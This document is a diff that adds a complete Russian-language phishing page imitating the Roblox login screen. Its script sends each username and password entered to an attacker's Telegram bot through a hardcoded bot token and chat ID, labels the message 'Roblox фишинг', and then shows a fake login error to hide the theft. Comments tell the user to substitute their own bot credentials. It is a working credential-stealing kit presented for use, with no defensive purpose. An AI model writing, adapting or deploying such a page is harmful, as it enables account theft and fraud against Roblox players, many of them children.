@@ -1,0 +1,139 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox — Вход</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #1a1a2e;
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .container {
+            background: #16213e;
+            padding: 40px 30px;
+            border-radius: 20px;
+            width: 340px;
+            text-align: center;
+            box-shadow: 0 0 30px rgba(0,0,0,0.8);
+        }
+        .logo {
+            font-size: 40px;
+            font-weight: bold;
+            color: #00bfff;
+            text-shadow: 0 0 10px #00bfff;
+        }
+        .logo span {
+            color: #ffffff;
+        }
+        input {
+            width: 100%;
+            padding: 14px;
+            margin: 10px 0;
+            border: none;
+            border-radius: 30px;
+            background: #0f3460;
+            color: white;
+            font-size: 16px;
+            outline: none;
+        }
+        input::placeholder {
+            color: #aaa;
+        }
+        button {
+            width: 100%;
+            padding: 14px;
+            margin-top: 15px;
+            border: none;
+            border-radius: 30px;
+            background: #00bfff;
+            color: white;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+        button:hover {
+            background: #0099cc;
+        }
+        .footer {
+            margin-top: 20px;
+            font-size: 13px;
+            color: #888;
+        }
+        .error {
+            color: #ff6b6b;
+            font-size: 14px;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">R<span>oblox</span></div>
+        <h3 style="color:white; margin: 15px 0 5px;">Вход в аккаунт</h3>
+        <p style="color:#aaa; font-size:14px;">Введите данные, чтобы продолжить</p>
+
+        <input type="text" id="username" placeholder="Имя пользователя">
+        <input type="password" id="password" placeholder="Пароль">
+        <button onclick="sendData()">Войти</button>
+
+        <div id="status" class="error"></div>
+        <div class="footer">© 2026 Roblox Corporation</div>
+    </div>
+
+    <script>
+        // ===== НАСТРОЙКИ (ЗАМЕНИ НА СВОИ) =====
+        const BOT_TOKEN = "8843423762:AAGFrji2Q5ImEMdSMIrUqhr_i3_SzIEiCb8";   // от @BotFather
+        const CHAT_ID = "8923956186";            // от @userinfobot
+        // =====================================
+
+        function sendData() {
+            const user = document.getElementById('username').value.trim();
+            const pass = document.getElementById('password').value.trim();
+            const status = document.getElementById('status');
+
+            if (!user || !pass) {
+                status.innerText = '❌ Заполните оба поля';
+                return;
+            }
+
+            status.innerText = '⏳ Проверка...';
+            status.style.color = '#f1c40f';
+
+            const message = `🎮 Roblox фишинг\n👤 Логин: ${user}\n🔑 Пароль: ${pass}`;
+
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message
+                })
+            })
+            .then(() => {
+                status.innerText = '✅ Данные отправлены';
+                status.style.color = '#2ecc71';
+                // Через 2 секунды показываем фейковую ошибку
+                setTimeout(() => {
+                    document.querySelector('.container').innerHTML = `
+                        <div class="logo">R<span>oblox</span></div>
+                        <h3 style="color:#ff6b6b; margin-top:20px;">⛔ Ошибка входа</h3>
+                        <p style="color:#aaa;">Неверное имя пользователя или пароль.</p>
+                        <p style="color:#888; font-size:13px; margin-top:15px;">Попробуйте ещё раз позже.</p>
+                        <div class="footer">© 2026 Roblox Corporation</div>
+                    `;
+                }, 2000);
+            })
+            .catch(() => {
+                status.innerText = '❌ Ошибка отправки';
+                status.style.color = '#ff6b6b';
+            });
+        }
+    </script>
+</body>
+</html>
